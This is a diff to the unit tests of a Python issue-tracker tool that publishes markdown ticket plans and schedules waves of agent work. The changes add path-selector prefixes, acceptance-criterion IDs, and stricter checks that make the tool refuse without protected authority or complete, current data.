@@ -36,7 +36,7 @@ pytest
 ### Ticket T1: Shared Error Types
 - Labels: ticket, ready-for-agent
 - Blocked by: none
-- Touches: src/shared/errors.py, tests/test_errors.py
+- Touches: literal:src/shared/errors.py, literal:tests/test_errors.py
 - Verification: pytest tests/test_errors.py
 
 **Scope**
@@ -46,12 +46,12 @@ pytest
 - Unrelated changes
 
 **Acceptance Criteria**
-- [ ] Errors carry cause and ID
+- [ ] AC-1: Errors carry cause and ID
 
 ### Ticket T2: Auth Service
 - Labels: ticket, ready-for-agent
 - Blocked by: T1
-- Touches: src/auth/**, tests/auth/**
+- Touches: glob:src/auth/**, glob:tests/auth/**
 - Verification: pytest tests/auth/
 
 **Scope**
@@ -61,12 +61,12 @@ pytest
 - Unrelated changes
 
 **Acceptance Criteria**
-- [ ] Login validates input
+- [ ] AC-2: Login validates input
 
 ### Ticket T3: Billing Service
 - Labels: ticket, ready-for-agent
 - Blocked by: T1
-- Touches: src/billing/**, tests/billing/**
+- Touches: glob:src/billing/**, glob:tests/billing/**
 - Verification: pytest tests/billing/
 
 **Scope**
@@ -76,7 +76,7 @@ pytest
 - Unrelated changes
 
 **Acceptance Criteria**
-- [ ] Invoice totals exact
+- [ ] AC-3: Invoice totals exact
 """
 
 
@@ -90,7 +90,7 @@ pytest
 ### Ticket  T1: Title With Two Spaces
 - Labels: ticket, ready-for-agent
 - Blocked by: none
-- Touches: src/a.py
+- Touches: literal:src/a.py
 - Verification: pytest tests/test_a.py
 
 **Scope**
@@ -100,7 +100,7 @@ pytest
 - Unrelated changes
 
 **Acceptance Criteria**
-- [ ] Works
+- [ ] AC-1: Works
 """
 
 SPACED_PARENT_PLAN = SPACED_HEADINGS_PLAN.replace("# Spaced Plan", "#  Spaced Plan", 1).replace(
@@ -232,7 +232,7 @@ class TestTrackerLogic(unittest.TestCase):
         self.assertIn("9", gh_cmd)
         self.assertIn("--blocked-by", gh_cmd)
 
-    def test_publish_plan_is_crash_safe_and_idempotent(self) -> None:
+    def test_unmanaged_publish_never_creates_or_updates_the_plan(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             plan_file = root / "plan.md"
@@ -253,62 +253,60 @@ class TestTrackerLogic(unittest.TestCase):
                 return subprocess.CompletedProcess(cmd, 0, stdout=json.dumps({"number": num, "url": f"http://x/{num}"}), stderr="")
 
             with mock.patch.object(bong_tracker, "run_cmd", side_effect=fake_run):
-                first = bong_tracker.publish_plan(plan_file, cfg, root)
-                self.assertEqual(first["parent_issue"], 100)
-                self.assertEqual([t["issue_number"] for t in first["tickets"]], [101, 102, 103])
-
-                # Second run must reuse persisted markers and create zero duplicates.
-                second = bong_tracker.publish_plan(plan_file, cfg, root)
-                self.assertFalse(second["parent_created"])
-                self.assertTrue(all(t["status"] == "existing" for t in second["tickets"]))
+                for _ in range(2):
+                    with self.assertRaises(RuntimeError):
+                        bong_tracker.publish_plan(plan_file, cfg, root)
+                self.assertEqual(remote, [])
+                self.assertEqual(plan_file.read_text(encoding="utf-8"), SAMPLE_PLAN)
 
     def test_compute_ready_wave_respects_blockers_conflicts_and_human(self) -> None:
         all_issues = [
-            {"number": 10, "title": "Spec", "state": "open", "labels": [{"name": "spec"}], "body": ""},
+            {"number": 10, "title": "Spec", "state": "open", "labels": [{"name": "spec"}], "body": "fixture spec"},
             {
                 "number": 11,
                 "title": "HITL key",
                 "state": "open",
                 "labels": [{"name": "ticket"}, {"name": "needs-human"}],
-                "body": "Parent: #10\nBlocked by: none\nTouches: .env",
+                "body": "Parent: #10\nBlocked by: none\nTouches: literal:.env",
             },
             {
                 "number": 12,
                 "title": "Auth API",
                 "state": "open",
                 "labels": [{"name": "ticket"}, {"name": "ready-for-agent"}],
-                "body": "Parent: #10\nBlocked by: none\nTouches: src/auth/**",
+                "body": "Parent: #10\nBlocked by: none\nTouches: glob:src/auth/**",
             },
             {
                 "number": 13,
                 "title": "Auth Tests",
                 "state": "open",
                 "labels": [{"name": "ticket"}, {"name": "ready-for-agent"}],
-                "body": "Parent: #10\nBlocked by: none\nTouches: src/auth/login.py",
+                "body": "Parent: #10\nBlocked by: none\nTouches: literal:src/auth/login.py",
             },
             {
                 "number": 14,
                 "title": "Billing API",
                 "state": "open",
                 "labels": [{"name": "ticket"}, {"name": "ready-for-agent"}],
-                "body": "Parent: #10\nBlocked by: none\nTouches: src/billing/**",
+                "body": "Parent: #10\nBlocked by: none\nTouches: glob:src/billing/**",
             },
             {
                 "number": 15,
                 "title": "Deploy Secret Step",
                 "state": "open",
                 "labels": [{"name": "ticket"}, {"name": "ready-for-agent"}],
-                "body": "Parent: #10\nBlocked by: #11\nTouches: deploy/**",
+                "body": "Parent: #10\nBlocked by: #11\nTouches: glob:deploy/**",
             },
         ]
-        res = bong_tracker.compute_ready_wave(all_issues, parent_id=10, max_workers=3)
-        self.assertEqual([t["number"] for t in res["wave"]], [12, 14])
+        res = verified_wave(all_issues, parent_id=10, max_workers=3)
+        self.assertEqual([t["number"] for t in res["wave"]], [12])
         self.assertEqual([t["number"] for t in res["deferred_conflicts"]], [13])
+        self.assertEqual([t["number"] for t in res["deferred_capacity"]], [14])
         self.assertEqual([t["number"] for t in res["needs_human"]], [11])
         self.assertEqual(res["waiting_on_blockers"][0]["blocked_by_human"], [11])
 
-    def test_ticket_close_requires_verified_flag(self) -> None:
-        with self.assertRaises(ValueError):
+    def test_ticket_close_requires_protected_authority(self) -> None:
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
             bong_tracker.ticket_close(self._config(), Path("."), "12", verified=False)
 
 
@@ -335,19 +333,49 @@ def make_issue(
 ) -> dict:
     """Return an issue dict whose body carries the Parent, Blocked by and Touches headers."""
     blockers = ", ".join(f"#{n}" for n in blocked_by) if blocked_by else "none"
-    text = f"Parent: #{parent}\nBlocked by: {blockers}\nTouches: {touches}\n{body}"
+    selectors = []
+    for value in touches.split(","):
+        value = value.strip()
+        if value and not value.startswith(("literal:", "glob:")):
+            value = ("glob:" if any(mark in value for mark in ("*", "?")) else "literal:") + value
+        selectors.append(value)
+    text = (f"Parent: #{parent}\nBlocked by: {blockers}\nTouches: {', '.join(selectors)}\n"
+            f"Verification: python -m unittest tests.test_fixture\n{body}\n"
+            "## Scope\nImplement the fixture.\n## Out of Scope\nOther work.\n"
+            "## Acceptance Criteria\n- [ ] AC-1: The fixture behavior works.\n")
     return {
         "number": number,
         "title": f"Ticket {number}",
         "state": state,
         "labels": [{"name": name} for name in labels],
+        "project": "github.com/example/repo",
+        "revision": "fixture-revision",
+        "blockedBy": [],
+        "_bong_blockers_complete": True,
         "body": text,
     }
 
 
 def make_spec(children: list[dict], number: int = 1) -> list[dict]:
-    spec = {"number": number, "title": "Spec", "state": "OPEN", "labels": [{"name": "spec"}], "body": ""}
+    spec = {"number": number, "title": "Spec", "state": "OPEN", "labels": [{"name": "spec"}],
+            "project": "github.com/example/repo", "revision": "fixture-revision", "body": "fixture spec"}
     return [spec, *children]
+
+
+def verified_wave(issues: list[dict], parent_id: int, max_workers: int = 3, lookup=None, **kwargs) -> dict:
+    """Use complete synthetic details and explicit issue-list completeness."""
+    details = {}
+    for issue in issues:
+        row = dict(issue)
+        row.setdefault("blockedBy", [])
+        row.setdefault("_bong_blockers_complete", True)
+        details[row["number"]] = row
+    def detail(number):
+        if number in details:
+            return details[number]
+        return lookup(number) if lookup is not None else None
+    return bong_tracker.compute_ready_wave(issues, parent_id, max_workers=max_workers, lookup=detail,
+                                           complete=True, **kwargs)
 
 
 def bucket_numbers(result: dict) -> set[int]:
@@ -458,11 +486,12 @@ class TestTrackerPaging(unittest.TestCase):
         self.assertEqual([_flag(cmd, "--limit") for cmd in list_calls], ["200"] * 4)
         self.assertEqual([_flag(cmd, "--page") for cmd in list_calls], ["1", "2", "3", "4"])
 
-    def test_gitlab_all_flag_stops_after_the_first_repeated_page(self) -> None:
+    def test_gitlab_all_flag_holds_on_a_repeated_page(self) -> None:
         issues = make_spec([make_issue(n, READY, f"src/mod{n}/**") for n in range(2, 252)])
         fake = FakeTracker(issues)
         with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            bong_tracker.list_issues(tracker_config("gitlab"), Path("."), state="all")
+            with self.assertRaisesRegex(RuntimeError, "repeated page"):
+                bong_tracker.list_issues(tracker_config("gitlab"), Path("."), state="all")
         list_calls = [cmd for cmd in fake.calls if cmd[1:3] == ["issue", "list"]]
         self.assertEqual(len(list_calls), 2)
 
@@ -484,11 +513,11 @@ class TestTrackerPaging(unittest.TestCase):
             listed = bong_tracker.list_issues(tracker_config("gitlab"), Path("."), state="open")
         self.assertEqual(sorted(iss["number"] for iss in listed), list(range(1, 252)))
 
-    def test_list_issues_gitlab_all_flag_never_duplicates(self) -> None:
+    def test_list_issues_gitlab_repeated_all_page_is_incomplete(self) -> None:
         issues = make_spec([make_issue(n, READY, f"src/mod{n}/**") for n in range(2, 252)])
         with mock.patch.object(bong_tracker, "run_cmd", new=FakeTracker(issues)):
-            listed = bong_tracker.list_issues(tracker_config("gitlab"), Path("."), state="all")
-        self.assertEqual(sorted(iss["number"] for iss in listed), list(range(1, 252)))
+            with self.assertRaisesRegex(RuntimeError, "repeated page"):
+                bong_tracker.list_issues(tracker_config("gitlab"), Path("."), state="all")
 
     def test_github_list_fails_when_fetch_limit_is_reached(self) -> None:
         issues = [make_issue(n, READY, f"src/mod{n}/**") for n in range(1, 5001)]
@@ -503,7 +532,7 @@ def _create_count(fake: FakeTracker) -> int:
 
 class TestPublishMarkers(unittest.TestCase):
     def _publish_twice(self, plan_text: str) -> tuple[Path, FakeTracker, dict, int]:
-        """Run publish_plan, then again on the marked file; return the file, fake, second result and creates after the first run."""
+        """Preview twice and retain the source file and recorded commands for assertions."""
         tmp = tempfile.TemporaryDirectory()
         self.addCleanup(tmp.cleanup)
         root = Path(tmp.name)
@@ -517,34 +546,28 @@ class TestPublishMarkers(unittest.TestCase):
                 return result
         fake = PersistentFake()
         with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            bong_tracker.publish_plan(plan_file, tracker_config("gitea"), root)
+            bong_tracker.publish_plan(plan_file, tracker_config("gitea"), root, dry_run=True)
             creates_after_first = _create_count(fake)
-            second = bong_tracker.publish_plan(plan_file, tracker_config("gitea"), root)
+            second = bong_tracker.publish_plan(plan_file, tracker_config("gitea"), root, dry_run=True)
         return plan_file, fake, second, creates_after_first
 
-    def test_marker_is_written_for_ticket_heading_with_two_spaces(self) -> None:
+    def test_ticket_heading_with_two_spaces_is_previewed_without_writing_a_marker(self) -> None:
         plan_file, fake, second, creates_after_first = self._publish_twice(SPACED_HEADINGS_PLAN)
-        self.assertEqual(creates_after_first, 2)
-        self.assertIn("### Ticket  T1: Title With Two Spaces\n<!-- bong-issue: #102 -->", plan_file.read_text(encoding="utf-8"))
-        self.assertEqual([t["status"] for t in second["tickets"]], ["existing"])
+        self.assertEqual(creates_after_first, 0)
+        self.assertEqual(plan_file.read_text(encoding="utf-8"), SPACED_HEADINGS_PLAN)
+        self.assertEqual([t["status"] for t in second["tickets"]], ["dry-run"])
         self.assertEqual(_create_count(fake), creates_after_first)
 
-    def test_parent_marker_is_written_for_title_with_two_spaces(self) -> None:
+    def test_parent_title_with_two_spaces_is_previewed_without_writing_a_marker(self) -> None:
         plan_file, fake, second, creates_after_first = self._publish_twice(SPACED_PARENT_PLAN)
-        self.assertIn("#  Spaced Plan\n<!-- bong-parent: #101 -->", plan_file.read_text(encoding="utf-8"))
+        self.assertEqual(plan_file.read_text(encoding="utf-8"), SPACED_PARENT_PLAN)
         self.assertFalse(second["parent_created"])
         self.assertEqual(_create_count(fake), creates_after_first)
 
-    def test_marker_goes_after_the_real_heading_not_after_a_fenced_copy(self) -> None:
+    def test_fenced_ticket_heading_does_not_create_an_assignment(self) -> None:
         text = "# Lint Plan\n\n## Tickets\n\n```markdown\n### Ticket T1: Example\n```\n\n" + ticket_block("T1")
-        with tempfile.TemporaryDirectory() as tmp:
-            path = Path(tmp) / "plan.md"
-            path.write_text(text, encoding="utf-8")
-            bong_tracker._insert_marker_after_heading(
-                path, bong_tracker.TICKET_HEADING_RE, "T1", "<!-- bong-issue: #101 -->"
-            )
-            lines = path.read_text(encoding="utf-8").splitlines()
-        self.assertEqual(lines[lines.index("<!-- bong-issue: #101 -->") - 1], "### Ticket T1: Title T1")
+        tickets = bong_tracker.parse_plan_markdown(text)["tickets"]
+        self.assertEqual([(ticket["id"], ticket["title"]) for ticket in tickets], [("T1", "Title T1")])
 
 
 class TestReadyWaveBuckets(unittest.TestCase):
@@ -557,7 +580,7 @@ class TestReadyWaveBuckets(unittest.TestCase):
             ],
             number=10,
         )
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=3)
+        res = verified_wave(issues, parent_id=10, max_workers=3)
         self.assertEqual([t["number"] for t in res["blocked"]], [20])
         self.assertEqual([t["number"] for t in res["wave"]], [22])
         self.assertEqual([t["number"] for t in res["deferred_conflicts"]], [21])
@@ -571,7 +594,7 @@ class TestReadyWaveBuckets(unittest.TestCase):
             ],
             number=10,
         )
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=3)
+        res = verified_wave(issues, parent_id=10, max_workers=3)
         self.assertEqual([t["number"] for t in res["in_review"]], [40])
         self.assertEqual(res["in_progress"], [])
         self.assertEqual([t["number"] for t in res["deferred_conflicts"]], [41])
@@ -585,7 +608,7 @@ class TestReadyWaveBuckets(unittest.TestCase):
             ],
             number=10,
         )
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=3)
+        res = verified_wave(issues, parent_id=10, max_workers=3)
         self.assertEqual(res["wave"], [])
         self.assertIs(res["stalled"], True)
 
@@ -593,13 +616,13 @@ class TestReadyWaveBuckets(unittest.TestCase):
         human = make_issue(30, ["ticket", "needs-human"], "src/a/**", blocked_by=[31], parent=10)
         dependency = make_issue(31, ["ticket", "blocked"], "src/b/**", parent=10)
         issues = make_spec([human, dependency], number=10)
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10)
+        res = verified_wave(issues, parent_id=10)
         self.assertEqual(res["needs_human"], [])
         self.assertEqual([row["open_blockers"] for row in res["waiting_on_blockers"]], [[31]])
         self.assertTrue(res["stalled"])
 
         dependency["state"] = "closed"
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10)
+        res = verified_wave(issues, parent_id=10)
         self.assertEqual([row["number"] for row in res["needs_human"]], [30])
         self.assertFalse(res["stalled"])
 
@@ -607,7 +630,7 @@ class TestReadyWaveBuckets(unittest.TestCase):
         for label, bucket in (("needs-grilling", "needs_grilling"), ("needs-triage", "needs_grilling"), ("ticket", "not_ready")):
             with self.subTest(label=label):
                 issues = make_spec([make_issue(30, [label], "src/a/**", parent=10)], number=10)
-                res = bong_tracker.compute_ready_wave(issues, parent_id=10)
+                res = verified_wave(issues, parent_id=10)
                 self.assertEqual([row["number"] for row in res[bucket]], [30])
                 self.assertFalse(res["stalled"])
 
@@ -617,13 +640,13 @@ class TestReadyWaveBuckets(unittest.TestCase):
             make_issue(41, READY, "src/y/**", parent=10),
             make_issue(42, READY, "src/z/**", parent=10),
         ], number=10)
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=2)
-        self.assertEqual([row["number"] for row in res["wave"]], [41])
-        self.assertEqual([row["number"] for row in res["deferred_capacity"]], [42])
+        res = verified_wave(issues, parent_id=10, max_workers=2)
+        self.assertEqual(res["wave"], [])
+        self.assertEqual([row["number"] for row in res["deferred_capacity"]], [41, 42])
 
     def test_not_stalled_when_a_wave_exists(self) -> None:
         issues = make_spec([make_issue(30, READY, "src/a/**", parent=10)], number=10)
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=3)
+        res = verified_wave(issues, parent_id=10, max_workers=3)
         self.assertIs(res["stalled"], False)
 
     def test_not_stalled_while_an_in_review_ticket_is_open(self) -> None:
@@ -634,14 +657,14 @@ class TestReadyWaveBuckets(unittest.TestCase):
             ],
             number=10,
         )
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=3)
+        res = verified_wave(issues, parent_id=10, max_workers=3)
         self.assertEqual(res["wave"], [])
         self.assertIs(res["stalled"], False)
 
     def test_not_stalled_when_every_child_is_closed(self) -> None:
         issues = make_spec([make_issue(30, ["ticket"], "src/a/**", state="CLOSED", parent=10)], number=10)
         issues[0]["body"] = "Legacy parent spec"
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=3)
+        res = verified_wave(issues, parent_id=10, max_workers=3)
         self.assertIs(res["stalled"], False)
         self.assertIs(res["all_children_closed"], True)
 
@@ -655,9 +678,9 @@ class TestReadyWaveBuckets(unittest.TestCase):
             ],
             number=10,
         )
-        res = bong_tracker.compute_ready_wave(issues, parent_id=10, max_workers=2)
-        self.assertEqual([t["number"] for t in res["wave"]], [50, 51])
-        self.assertEqual([t["number"] for t in res["deferred_capacity"]], [52])
+        res = verified_wave(issues, parent_id=10, max_workers=2)
+        self.assertEqual([t["number"] for t in res["wave"]], [50])
+        self.assertEqual([t["number"] for t in res["deferred_capacity"]], [51, 52])
         self.assertEqual([t["number"] for t in res["deferred_conflicts"]], [53])
 
     def test_blocker_outside_fetched_issues_is_looked_up_once(self) -> None:
@@ -671,16 +694,17 @@ class TestReadyWaveBuckets(unittest.TestCase):
 
         def lookup(num: int) -> dict:
             calls.append(num)
-            return {"number": num, "state": "CLOSED", "body": ""}
+            return {"number": num, "state": "CLOSED", "body": "", "project": "github.com/example/repo"}
 
-        res = bong_tracker.compute_ready_wave(issues, parent_id=1, max_workers=3, lookup=lookup)
+        res = verified_wave(issues, parent_id=1, max_workers=3, lookup=lookup)
         self.assertEqual(calls, [99])
-        self.assertEqual([t["number"] for t in res["wave"]], [60, 61])
+        self.assertEqual([t["number"] for t in res["wave"]], [60])
+        self.assertEqual([t["number"] for t in res["deferred_capacity"]], [61])
         self.assertEqual(res["unresolved_blockers"], [])
 
     def test_blocker_that_cannot_be_found_counts_as_open_and_is_named(self) -> None:
         issues = make_spec([make_issue(60, READY, "src/a/**", blocked_by=[99])])
-        res = bong_tracker.compute_ready_wave(issues, parent_id=1, max_workers=3, lookup=lambda num: None)
+        res = verified_wave(issues, parent_id=1, max_workers=3, lookup=lambda num: None)
         self.assertEqual(res["wave"], [])
         self.assertEqual(res["unresolved_blockers"], [99])
         self.assertEqual(res["waiting_on_blockers"][0]["open_blockers"], [99])
@@ -689,12 +713,14 @@ class TestReadyWaveBuckets(unittest.TestCase):
 class TestTrackerCommands(unittest.TestCase):
     def test_ready_wave_cli_looks_up_blocker_by_number(self) -> None:
         issues = make_spec([make_issue(60, READY, "src/a/**", blocked_by=[99])])
-        closed = {"number": 99, "title": "Old", "state": "CLOSED", "labels": [], "body": ""}
+        closed = {"number": 99, "title": "Old", "state": "CLOSED", "labels": [], "body": "",
+                  "project": "github.com/example/repo"}
         fake = FakeTracker(issues, views={99: closed})
         result = run_tracker(tracker_config("github"), fake, ["ready-wave", "--parent", "1"])
         self.assertEqual(result.exit_code, 0, result.stderr)
         self.assertTrue(any(cmd[1:4] == ["issue", "view", "99"] for cmd in fake.calls))
-        self.assertEqual([t["number"] for t in json.loads(result.stdout)["wave"]], [60])
+        self.assertEqual(json.loads(result.stdout)["wave"], [])
+        self.assertEqual([t["number"] for t in json.loads(result.stdout)["not_ready"]], [60])
 
     def test_ready_wave_cli_names_blocker_it_cannot_find(self) -> None:
         issues = make_spec([make_issue(60, READY, "src/a/**", blocked_by=[99])])
@@ -739,10 +765,12 @@ class TestTrackerCommands(unittest.TestCase):
             with self.subTest(platform=platform):
                 fake = FakeTracker(views={5: make_issue(5, ["ticket", "in-progress"], "src/a.py")})
                 result = run_tracker(tracker_config(platform), fake, ["ticket-state", "5", "in-review"])
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                self.assertEqual(result.stdout, '{"status":"ok","issue":"5","state":"in-review"}\n')
+                self.assertNotEqual(result.exit_code, 0)
                 edits = [cmd for cmd in fake.calls if cmd[1:3] in (["issue", "edit"], ["issue", "update"])]
-                self.assertEqual(edits, [command])
+                self.assertEqual(edits, [])
+                cli = {"github": "gh", "gitea": "gt", "gitlab": "glab"}[platform]
+                self.assertEqual(bong_tracker.build_label_edit_cmd(platform, cli, "Bongbetic/demo", "5",
+                    ["in-review"], ["ready-for-agent", "in-progress", "blocked", "needs-human", "needs-grilling", "needs-triage"]), command)
 
     def test_ticket_state_rejects_unknown_state_before_any_command(self) -> None:
         fake = FakeTracker()
@@ -750,23 +778,20 @@ class TestTrackerCommands(unittest.TestCase):
         self.assertEqual(result.exit_code, 2)
         self.assertEqual(fake.calls, [])
 
-    def test_ticket_label_still_builds_its_edit_command(self) -> None:
+    def test_ticket_label_refuses_without_protected_host(self) -> None:
         fake = FakeTracker()
         result = run_tracker(
             tracker_config("github"), fake, ["ticket-label", "5", "--add", "prototype", "--remove", "in-progress"]
         )
-        self.assertEqual(result.exit_code, 0, result.stderr)
+        self.assertNotEqual(result.exit_code, 0)
         edits = [cmd for cmd in fake.calls if cmd[0] != "git"]
-        self.assertEqual(
-            edits,
-            [["gh", "issue", "edit", "5", "--add-label", "prototype", "--remove-label", "in-progress", "-R", "Bongbetic/demo"]],
-        )
+        self.assertEqual(edits, [])
 
-    def test_ensure_labels_creates_awaiting_merge_and_in_review(self) -> None:
-        with mock.patch.object(bong_tracker, "run_cmd", new=FakeTracker()):
-            names = bong_tracker.ensure_labels(tracker_config("github"), Path("."))
-        self.assertIn("awaiting-merge", names)
-        self.assertIn("in-review", names)
+    def test_ensure_labels_requires_protected_host(self) -> None:
+        with mock.patch.object(bong_tracker, "run_cmd") as run:
+            with self.assertRaises(RuntimeError):
+                bong_tracker.ensure_labels(tracker_config("github"), Path("."))
+            run.assert_not_called()
 
     def test_awaiting_merge_label_says_a_person_merges(self) -> None:
         self.assertIn(
@@ -780,14 +805,12 @@ class TestTrackerCommands(unittest.TestCase):
         default = run_tracker(tracker_config("github"), fake, ["ready-wave", "--parent", "1"])
         self.assertEqual(default.exit_code, 0, default.stderr)
         self.assertNotIn("SECRET BODY TEXT", default.stdout)
-        self.assertEqual(
-            json.loads(default.stdout)["wave"],
-            [{"number": 2, "title": "Ticket 2", "labels": ["ready-for-agent", "ticket"], "touches": ["src/a/**"], "blockers": []}],
-        )
+        self.assertEqual(json.loads(default.stdout)["wave"], [])
+        self.assertEqual(json.loads(default.stdout)["not_ready"][0]["touches"], ["glob:src/a/**"])
         full = run_tracker(tracker_config("github"), fake, ["ready-wave", "--parent", "1", "--full"])
         self.assertEqual(full.exit_code, 0, full.stderr)
         self.assertIn("SECRET BODY TEXT", full.stdout)
-        self.assertEqual(json.loads(full.stdout)["wave"][0]["blocked_by"], [])
+        self.assertEqual(json.loads(full.stdout)["not_ready"][0]["blocked_by"], [])
 
     def test_ticket_view_default_is_brief_and_full_has_body_and_comments(self) -> None:
         view = {
@@ -795,7 +818,7 @@ class TestTrackerCommands(unittest.TestCase):
             "title": "Auth",
             "state": "OPEN",
             "labels": [{"name": "ticket"}],
-            "body": "Parent: #1\nBlocked by: #3\nTouches: src/a/**\nSECRET BODY TEXT",
+            "body": "Parent: #1\nBlocked by: #3\nTouches: glob:src/a/**\nSECRET BODY TEXT",
             "comments": [{"body": "COMMENT TEXT"}],
             "url": "https://example.test/5",
         }
@@ -806,7 +829,7 @@ class TestTrackerCommands(unittest.TestCase):
         self.assertNotIn("COMMENT TEXT", brief.stdout)
         self.assertEqual(
             json.loads(brief.stdout),
-            {"number": 5, "title": "Auth", "labels": ["ticket"], "touches": ["src/a/**"], "blockers": [3], "state": "OPEN"},
+            {"number": 5, "title": "Auth", "labels": ["ticket"], "touches": ["glob:src/a/**"], "blockers": [3], "state": "OPEN"},
         )
         full = run_tracker(tracker_config("github"), fake, ["ticket-view", "5", "--full"])
         self.assertEqual(full.exit_code, 0, full.stderr)
@@ -832,6 +855,107 @@ class TestTrackerCommands(unittest.TestCase):
         self.assertEqual(fake.calls, [])
 
 
+class TestInjectedProviderProjection(unittest.TestCase):
+    """Offline provider fixtures do not qualify a live host or authorize dispatch."""
+
+    class Provider:
+        project = "github.com/bongbetic/demo"
+
+        def __init__(self, *, stale=False, foreign=False, incomplete_human=False, foreign_scope=False):
+            self.stale, self.foreign = stale, foreign
+            self.incomplete_human, self.foreign_scope = incomplete_human, foreign_scope
+            self.calls = {}
+            self.rows = {
+                1: {"number": 1, "title": "Spec", "state": "open", "body": "Approved spec",
+                    "labels": ["spec"], "project": self.project, "revision": "r1"},
+                2: {"number": 2, "title": "Ready", "state": "open",
+                    "body": "Parent: #1\nBlocked by: #4\nTouches: literal:src/a.py\n"
+                            "Verification: python -m unittest tests.test_a\n"
+                            "## Scope\nRender the page.\n## Out of Scope\nChange other pages.\n"
+                            "## Acceptance Criteria\n- [ ] AC-1: The saved page renders.",
+                    "labels": ["ticket", "ready-for-agent"], "project": self.project, "revision": "r1"},
+                3: {"number": 3, "title": "Human", "state": "open",
+                    "body": "Parent: #1\nBlocked by: none\nTouches: literal:src/b.py\n"
+                            "Verification: python -m unittest tests.test_b\n"
+                            "## Scope\nReview the copy.\n## Out of Scope\nChange behavior.\n"
+                            "## Acceptance Criteria\n- [ ] AC-2: The copy is approved.",
+                    "labels": ["ticket", "needs-human"], "project": self.project, "revision": "r1"},
+                4: {"number": 4, "title": "Resolved blocker", "state": "closed", "body": "Resolved",
+                    "labels": [], "project": self.project, "revision": "r1"},
+            }
+
+        def snapshot_scope(self):
+            return {"platform": "github", "project": "elsewhere/project" if self.foreign_scope else self.project,
+                    "states": "all"}
+
+        def issues_page(self, cursor):
+            return {"items": [{"number": n, "revision": "r1"} for n in self.rows], "next": None, "complete": True}
+
+        def issue_detail(self, number):
+            self.calls[number] = self.calls.get(number, 0) + 1
+            row = dict(self.rows[number])
+            if number == 2 and self.stale and self.calls[number] > 1:
+                row["revision"] = "r2"
+            if number == 3 and self.foreign:
+                row["project"] = "elsewhere/project"
+            return row
+
+        def blockers_page(self, number, cursor):
+            if number == 3 and self.incomplete_human:
+                return {"items": [], "next": None, "complete": False}
+            if number == 2 and cursor is None:
+                return {"items": [], "next": "later", "complete": False}
+            if number == 2:
+                return {"items": [{"number": 4, "project": self.project}], "next": None, "complete": True}
+            return {"items": [], "next": None, "complete": True}
+
+    def _run(self, provider):
+        main = bong_tracker.main
+        fake = FakeTracker()
+        config = tracker_config("github")
+        config.pop("runtime")
+        with mock.patch.object(bong_tracker, "main", side_effect=lambda argv: main(argv, provider=provider)):
+            result = run_tracker(config, fake, ["ready-wave", "--parent", "1"])
+        self.assertEqual(fake.calls, [["git", "remote", "get-url", "origin"]])
+        return result
+
+    def test_complete_refreshed_snapshot_projects_ready_and_human_without_dispatch(self) -> None:
+        provider = self.Provider()
+        result = self._run(provider)
+        self.assertEqual(result.exit_code, 0, result.stderr)
+        out = json.loads(result.stdout)
+        self.assertEqual([row["number"] for row in out["wave"]], [2])
+        self.assertEqual([row["number"] for row in out["needs_human"]], [3])
+        self.assertEqual(out["max_workers"], 1)
+        self.assertIn("read-only projection", out["authority"])
+        self.assertEqual(provider.calls, {1: 2, 2: 2, 3: 2, 4: 2})
+
+        rows = [dict(row, blockedBy=[], _bong_blockers_complete=True) for row in provider.rows.values()]
+        stock = run_tracker(tracker_config("github"), FakeTracker(rows), ["ready-wave", "--parent", "1"])
+        self.assertEqual(stock.exit_code, 0, stock.stderr)
+        self.assertEqual(json.loads(stock.stdout)["wave"], [])
+
+    def test_incomplete_stale_and_cross_project_observations_hold(self) -> None:
+        for options in ({"incomplete_human": True}, {"stale": True}, {"foreign": True}, {"foreign_scope": True}):
+            with self.subTest(options=options):
+                result = self._run(self.Provider(**options))
+                self.assertEqual(result.exit_code, 1)
+                self.assertEqual(result.stdout, "")
+                self.assertTrue(json.loads(result.stderr)["error"])
+
+    def test_changed_detail_holds_other_candidates_too(self) -> None:
+        provider = self.Provider()
+        rows = [dict(row, blockedBy=[], _bong_blockers_complete=True) for row in provider.rows.values()]
+        for changed in ({"revision": "r2"}, {"project": "elsewhere/project"}):
+            with self.subTest(changed=changed):
+                details = {row["number"]: dict(row) for row in rows}
+                details[3].update(changed)
+                out = bong_tracker.compute_ready_wave(rows, 1, lookup=details.get, complete=True)
+                self.assertEqual(out["wave"], [])
+                self.assertEqual(out["needs_human"], [])
+                self.assertEqual({row["number"] for row in out["not_ready"]}, {2, 3})
+
+
 def plan_with(*blocks: str, title: str = "Lint Plan") -> str:
     return f"# {title}\n\n## End-to-End Verification\npytest\n\n## Tickets\n\n" + "\n".join(blocks)
 
@@ -840,9 +964,9 @@ def ticket_block(
     tid: str = "T1",
     labels: str | None = "ticket, ready-for-agent",
     blocked_by: str | None = "none",
-    touches: str | None = "src/a.py",
+    touches: str | None = "literal:src/a.py",
     verification: str | None = "pytest tests/test_a.py",
-    acceptance: str | None = "- [ ] Works",
+    acceptance: str | None = "- [ ] AC-1: Works",
 ) -> str:
     """One ticket block; a None field is left out of the block, an empty string is written empty."""
     lines = [f"### Ticket {tid}: Title {tid}"]
@@ -872,8 +996,7 @@ class TestPlanLint(unittest.TestCase):
             ("missing-touches", plan_with(ticket_block("T1", touches="none"))),
             ("missing-acceptance", plan_with(ticket_block("T1", acceptance=None))),
             ("missing-verification", plan_with(ticket_block("T1", verification=None))),
-            ("missing-verification", plan_with(ticket_block("T1", verification=""))),
-            ("touches-spaces", plan_with(ticket_block("T1", touches="src/a.py src/b.py"))),
+            ("touches-spaces", plan_with(ticket_block("T1", touches="literal:src/a.py src/b.py"))),
             ("unknown-blocker", plan_with(ticket_block("T1", blocked_by="T9"))),
             ("no-tickets", "# Lint Plan\n\n## Goal\nNothing yet.\n"),
